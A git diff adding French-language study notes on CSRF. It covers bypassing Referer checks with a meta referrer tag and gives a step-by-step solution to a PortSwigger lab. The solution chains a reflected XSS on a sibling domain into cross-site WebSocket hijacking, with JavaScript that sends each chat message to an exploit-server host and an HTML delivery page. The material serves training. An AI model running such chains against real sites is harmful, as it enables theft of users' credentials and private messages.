@@ -102,6 +102,15 @@ document.location = 'https://vulnerable-website.com/account/transfer-payment?rec
 - Une faille qui permet de déclencher une requête secondaire arbitraire (XSS, par exemple) sur un domaine frère compromet les défenses de tous les domaines du site.
 - Si le site cible utilise des WebSockets, penser au CSWSH (Cross-Site WebSocket Hijacking) : c'est un CSRF qui vise la phase d'établissement de la connexion WebSocket. Voir le cours WebSockets.
 
+ **Contourner les défenses CSRF basées sur le Referer**
+ - Certaines applications utilisent l'en-tête `Referer` plutôt qu'un jeton, en vérifiant que la requête vient de leur propre domaine. Moins efficace, souvent contournable.
+- `Referer` : en-tête de requête optionnel (mal orthographié dans la spécification HTTP) qui contient l'URL de la page ayant mené à la ressource demandée. Le navigateur l'ajoute automatiquement quand l'utilisateur déclenche une requête (clic sur un lien, envoi d'un formulaire).
+- La page source peut le supprimer ou le modifier, souvent pour des raisons de confidentialité.
+- Certaines applications valident `Referer` quand il est présent, mais sautent la validation quand il est absent.
+- L'attaquant fait supprimer l'en-tête par le navigateur de la victime. Le moyen le plus simple : une balise META dans la page qui héberge l'attaque.
+```html
+<meta name="referrer" content="never">
+```
 ## Comment détecter
 - 
 
@@ -459,4 +468,40 @@ This lab's live chat feature is vulnerable to cross-site WebSocket hijacking (CS
 To do this, use the provided exploit server to perform a CSWSH attack that exfiltrates the victim's chat history to the default Burp Collaborator server. The chat history contains the login credentials in plain text.
 
 If you haven't done so already, we recommend completing our topic on WebSocket vulnerabilities before attempting this lab.
+#### Solution
+1. Reconnaissance du lab principal. Visiter `/chat` sans authentification : la page expose un formulaire qui pointe vers `wss://<lab-id>.web-security-academy.net/chat` et charge `/resources/js/chat.js`. À l'ouverture de la WebSocket, le client envoie `READY` et le serveur rejoue l'historique du chat.
+
+2. Trouver le sibling. La réponse à `GET /resources/js/chat.js` porte un header `Access-Control-Allow-Origin: https://cms-<lab-id>.web-security-academy.net`. Ce sibling partage l'eTLD+1 `web-security-academy.net` avec le lab, donc une requête de `cms-<lab-id>...` vers `<lab-id>...` est same-site : Strict envoie le cookie `session` de la victime sur une WebSocket initiée depuis le sibling.
+
+3. XSS reflétée sur le sibling. `GET https://cms-<lab-id>.web-security-academy.net/login?username=X&password=x` renvoie `<p>Invalid username: X</p>` sans échappement. Le serveur accepte GET autant que POST, donc la XSS se déclenche via simple navigation top-level.
+
+4. Script CSWSH à injecter. Ouvrir une WebSocket vers le chat du lab, envoyer `READY`, exfiltrer chaque message reçu vers le logger de l'exploit server (toute requête HTTP vers lui est consignée dans `/log`) :
+```js
+var ws = new WebSocket("wss://<lab-id>.web-security-academy.net/chat");
+ws.onmessage = function(e) {
+    fetch("https://<exploit-id>.exploit-server.net/exfil?d=" + encodeURIComponent(e.data));
+};
+ws.onopen = function() { ws.send("READY"); };
+```
+
+5. URL-encoder entièrement `<script>...</script>` et le poser dans le paramètre `username` de l'URL `https://cms-<lab-id>.web-security-academy.net/login?username=<encoded-script>&password=x`.
+
+6. Exploit HTML à déposer sur l'exploit server (`responseBody`) :
+```html
+<script>
+    document.location = "https://cms-<lab-id>.web-security-academy.net/login?username=<URL-ENCODED-SCRIPT>&password=x";
+</script>
+```
+
+7. `Store`, `Deliver exploit to victim`, puis consulter `/log` sur l'exploit server. Les messages exfiltrés apparaissent comme des requêtes `GET /exfil?d=...` depuis l'IP de la victime. URL-décoder la valeur de `d` pour obtenir des objets JSON du type `{"user":"Hal Pline","content":"No problem carlos, it's <password>"}`.
+
+8. Login `carlos:<password>` sur `https://<lab-id>.web-security-academy.net/login`. Le lab bascule à Solved après visite authentifiée de `/my-account?id=carlos`.
+
+### Lab: CSRF where Referer validation depends on header being present
+This lab's email change functionality is vulnerable to CSRF. It attempts to block cross domain requests but has an insecure fallback.
+
+To solve the lab, use your exploit server to host an HTML page that uses a CSRF attack to change the viewer's email address.
+
+You can log in to your own account using the following credentials: `wiener:peter`
+
 #### Solution
